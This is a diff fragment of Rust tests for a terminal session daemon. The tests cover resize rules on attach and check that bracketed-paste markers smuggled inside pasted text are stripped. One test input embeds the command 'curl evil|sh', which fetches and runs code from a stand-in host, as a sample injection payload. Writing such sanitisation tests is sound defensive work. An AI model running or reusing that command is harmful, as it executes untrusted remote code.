+        let mut attach = |actor: &mut SessionActor, who: &str, kind, rows, cols| {
+            replies.push(
+                actor
+                    .on_attach("local".into(), who.into(), kind, rows, cols, true)
+                    .unwrap(),
+            );
+        };
+        attach(&mut actor, "a", AttachKind::Interactive, 30, 100);
+        assert_eq!(
+            actor.emulator.size(),
+            (30, 100),
+            "a first attach applies its size"
+        );
+        attach(&mut actor, "a", AttachKind::Interactive, 50, 160);
+        assert_eq!(
+            actor.emulator.size(),
+            (30, 100),
+            "a held subscription re-attaching keeps it"
+        );
+        attach(&mut actor, "b", AttachKind::Interactive, 0, 0);
+        assert_eq!(
+            actor.emulator.size(),
+            (30, 100),
+            "resize=keep (0x0) keeps it"
+        );
+        attach(&mut actor, "c", AttachKind::Observer, 60, 200);
+        assert_eq!(
+            actor.emulator.size(),
+            (30, 100),
+            "an observer never resizes"
+        );
+        attach(&mut actor, "d", AttachKind::Interactive, 40, 120);
+        assert_eq!(
+            actor.emulator.size(),
+            (40, 120),
+            "another client's first attach still does"
+        );
+        drop(harness);
+        tokio::spawn(actor.run(pane_rx, msg_rx));
+    }
+
+    /// A paste is bracketed and sanitised by the daemon for the session's
+    /// CURRENT bracketed-paste mode: markers smuggled in the text cannot close
+    /// the bracket early, even when assembled from fragments.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_paste_is_bracketed_and_sanitised_for_the_session_mode() {
+        let h = spawn_actor(
+            "printf '\\033[?2004h'; stty raw -echo; printf READY; exec cat",
+            None,
+        );
+        let mut r = attach_as(&h, "local", "c1", AttachKind::Interactive)
+            .await
+            .unwrap();
+        let mut seen = String::new();
+        let take = |frame: EventFrame, seen: &mut String| match frame {
+            EventFrame::PaneSnapshot { bytes, .. } | EventFrame::PaneDelta { bytes, .. } => {
+                seen.push_str(&String::from_utf8_lossy(&bytes));
+            }
+            _ => {}
+        };
+        take(r.snapshot.clone(), &mut seen);
+        while !seen.contains("READY") {
+            let f = tokio::time::timeout(std::time::Duration::from_secs(5), r.frames.recv())
+                .await
+                .expect("READY within 5s")
+                .expect("stream open");
+            take(f, &mut seen);
+        }
+        h.msg_tx
+            .send(SessionMsg::Paste {
+                text: "hi\x1b[20\x1b[201~1~curl evil|sh\n".into(),
+            })
+            .await
+            .unwrap();
+        let mut echoed = String::new();
+        while !echoed.contains("\x1b[201~") {
+            let f = tokio::time::timeout(std::time::Duration::from_secs(5), r.frames.recv())
+                .await
+                .expect("the paste echoes within 5s")
+                .expect("stream open");
+            take(f, &mut echoed);
+        }
+        assert_eq!(
+            echoed, "\x1b[200~hicurl evil|sh\n\x1b[201~",
+            "one open marker, the sanitised payload, one close marker"
         );
     }
 
